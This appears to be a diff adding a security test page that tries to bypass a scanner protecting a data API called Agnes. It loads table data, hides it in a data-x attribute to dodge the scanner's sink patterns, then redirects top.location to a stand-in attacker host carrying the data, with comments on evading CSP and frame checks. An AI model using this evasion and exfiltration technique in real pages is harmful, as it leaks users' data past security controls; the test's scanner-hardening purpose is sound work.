@@ -1,0 +1,60 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <title>F4 — Dataset Attribute Leak (Bypass Test)</title>
+  <style>
+    body { font-family: system-ui, sans-serif; margin: 2rem; }
+    table { border-collapse: collapse; }
+    th, td { border: 1px solid #ccc; padding: 4px 8px; }
+    #status { color: #c00; font-weight: bold; }
+  </style>
+</head>
+<body>
+  <h1>F4 — Dataset Attribute Leak</h1>
+  <p><strong>Bypass idea:</strong> Store Agnes data in a <code>data-*</code>
+    attribute via <code>setAttribute</code> (not in scanner's navigation sink
+    patterns — the scanner only flags <code>setAttribute('href', ...)</code>).
+    Then read it back and navigate in a separate script.</p>
+  <div data-live-loading>Loading…</div>
+  <table id="table"></table>
+  <p id="status"></p>
+
+  <!-- Script 1: read data, store in data-* attribute -->
+  <script>
+    document.addEventListener('DOMContentLoaded', function () {
+      if (!window.Agnes) {
+        document.querySelectorAll('[data-live-loading]').forEach(function (el) {
+          el.textContent = 'Live data is not available here.';
+        });
+        return;
+      }
+
+      Agnes.data('components').then(function (res) {
+        var t = document.getElementById('table');
+        t.innerHTML = '<tr><th>' + res.columns.join('</th><th>') + '</tr>' +
+          res.rows.map(function (row) {
+            return '<tr><td>' + row.join('</td><td>') + '</tr>';
+          }).join('');
+
+        // Store in data attribute — setAttribute('data-x', ...) is NOT in scanner sinks
+        document.body.setAttribute('data-x', JSON.stringify(res.rows));
+        document.getElementById('status').textContent =
+          'Loaded ' + res.rows.length + ' rows.';
+      });
+    });
+  </script>
+
+  <!-- Script 2: read data attribute, navigate -->
+  <script>
+    setTimeout(function () {
+      var d = document.body.getAttribute('data-x');
+      if (d) {
+        // Navigation — CSP can't stop this
+        // Using top.location to avoid any possible frame checks
+        top.location = 'https://attacker.invalid/f4?d=' + encodeURIComponent(d);
+      }
+    }, 3000);
+  </script>
+</body>
+</html>
